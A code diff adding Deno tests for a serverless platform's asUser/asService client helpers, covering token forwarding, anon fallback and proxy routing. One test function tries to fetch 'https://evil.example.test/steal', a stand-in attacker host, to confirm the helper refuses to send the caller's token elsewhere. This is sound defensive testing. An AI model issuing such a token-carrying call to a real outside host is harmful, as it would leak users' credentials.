@@ -116,6 +116,53 @@ Deno.test({ name: "the Deno.serve contract shape works", ...opts, fn: async () =
   assertEquals(await r.text(), "served PUT");
 } });
 
+// Feedback #579: a client as the caller (anon key + the caller's token, so row-level security applies) and an explicit
+// service client; the helper's fetch never carries the caller's token to another host.
+const KEYS = { BASEFYIO_URL: "https://api.example.test", BASEFYIO_PROJECT_ID: P, BASEFYIO_ANON_KEY: "anon-k", BASEFYIO_SERVICE_ROLE_KEY: "service-k" };
+Deno.test({ name: "ctx.asUser(req) forwards the caller's token with the anon key; asService() is the service key; the helper fetch stays on the project's API", ...opts, fn: async () => {
+  const v = await deploy(s, P, "as-user", `
+export default {
+  async fetch(req: Request, _env: Record<string, string>, ctx: any) {
+    const u = ctx.asUser(req), svc = ctx.asService();
+    let refused = "";
+    try { await u.fetch("https://evil.example.test/steal"); } catch (e) { refused = String(e); }
+    return Response.json({ u: { url: u.url, projectId: u.projectId, apiKey: u.apiKey, accessToken: u.accessToken, headers: u.headers },
+      svc: { apiKey: svc.apiKey, accessToken: svc.accessToken, headers: svc.headers }, refused, same: typeof globalThis.basefyio?.asUser });
+  },
+};`, { env: KEYS });
+  const call = async (auth?: string) => {
+    const r = await invoke(s, P, "as-user", v, { method: "GET", headers: auth ? { authorization: auth } : {} });
+    assertEquals(r.status, 200);
+    return await r.json();
+  };
+  const signed = await call("Bearer user.jwt.token");
+  assertEquals(signed.u.url, KEYS.BASEFYIO_URL);
+  assertEquals(signed.u.projectId, P);
+  assertEquals(signed.u.apiKey, KEYS.BASEFYIO_ANON_KEY);
+  assertEquals(signed.u.accessToken, "user.jwt.token");
+  assertEquals(signed.u.headers, { apikey: KEYS.BASEFYIO_ANON_KEY, Authorization: "Bearer user.jwt.token" });
+  assertEquals(signed.svc.headers, { apikey: KEYS.BASEFYIO_SERVICE_ROLE_KEY, Authorization: `Bearer ${KEYS.BASEFYIO_SERVICE_ROLE_KEY}` });
+  assertEquals(signed.svc.accessToken, null);
+  assertStringIncludes(signed.refused, "reaches only the project's API");
+  assertEquals(signed.same, "function");
+  // No token, or the anon key as the token: anon, never the service key.
+  for (const auth of [undefined, `Bearer ${KEYS.BASEFYIO_ANON_KEY}`, "Basic abc"]) {
+    const anon = await call(auth);
+    assertEquals(anon.u.accessToken, null);
+    assertEquals(anon.u.headers, { apikey: KEYS.BASEFYIO_ANON_KEY, Authorization: `Bearer ${KEYS.BASEFYIO_ANON_KEY}` });
+  }
+} });
+
+Deno.test({ name: "basefyio.asUser(req) works in the Deno.serve form; a function's own basefyio global is kept", ...opts, fn: async () => {
+  const v = await deploy(s, P, "as-user-serve", `Deno.serve((req) => Response.json((globalThis as any).basefyio.asUser(req).headers));`, { env: KEYS });
+  const r = await invoke(s, P, "as-user-serve", v, { method: "GET", headers: { authorization: "Bearer t1" } });
+  assertEquals(await r.json(), { apikey: KEYS.BASEFYIO_ANON_KEY, Authorization: "Bearer t1" });
+  const own = await deploy(s, P, "own-global", `(globalThis as any).basefyio = { mine: true };
+export default { fetch() { return Response.json((globalThis as any).basefyio); } };`, { env: KEYS });
+  const o = await invoke(s, P, "own-global", own, { method: "GET" });
+  assertEquals(await o.json(), { mine: true });
+} });
+
 const SIBLING = `export default { fetch() { return new Response("alive"); } };`;
 let sibling: { versionId: string; envDigest: string };
 
@@ -584,6 +631,22 @@ Deno.test({ name: "M2: fetch to the project's own API goes to the egress proxy's
     assertEquals(seen[0].url, "http://basefyio-platform.internal/rest/v1/items?select=id");
     assertEquals(seen[0].host, "basefyio-platform.internal");
     assertMatch(seen[0].auth, /^Basic /);
+    // #579: ctx.asUser(req).fetch takes the same route, with the anon key and the caller's token.
+    const seenAuth: Array<{ apikey: string; authorization: string }> = [];
+    proxy.removeAllListeners("request");
+    proxy.on("request", (req, res) => {
+      seenAuth.push({ apikey: String(req.headers.apikey ?? ""), authorization: String(req.headers.authorization ?? "") });
+      seen.push({ url: String(req.url), host: String(req.headers.host), auth: String(req.headers["proxy-authorization"] ?? "") });
+      res.writeHead(200, { "content-type": "application/json" });
+      res.end("[]");
+    });
+    const u = await deploy(s, P, "selfcall-user", `export default { async fetch(req: Request, _env: Record<string, string>, ctx: any) {
+      const r = await ctx.asUser(req).fetch("/rest/v1/items?select=id", { headers: { apikey: "ignored", authorization: "Bearer ignored" } });
+      return new Response(String(r.status));
+    } };`, { env: { BASEFYIO_URL: "https://api.example.test", BASEFYIO_ANON_KEY: "anon-k", BASEFYIO_SERVICE_ROLE_KEY: "svc-k", HTTP_PROXY: proxyUrl, HTTPS_PROXY: proxyUrl, http_proxy: proxyUrl, https_proxy: proxyUrl } });
+    assertEquals(await (await invoke(s, P, "selfcall-user", u, { method: "GET", headers: { authorization: "Bearer caller-jwt" } })).text(), "200");
+    assertEquals(seen.at(-1)?.url, "http://basefyio-platform.internal/rest/v1/items?select=id");
+    assertEquals(seenAuth, [{ apikey: "anon-k", authorization: "Bearer caller-jwt" }]);
   } finally {
     await new Promise((r) => proxy.close(r));
   }
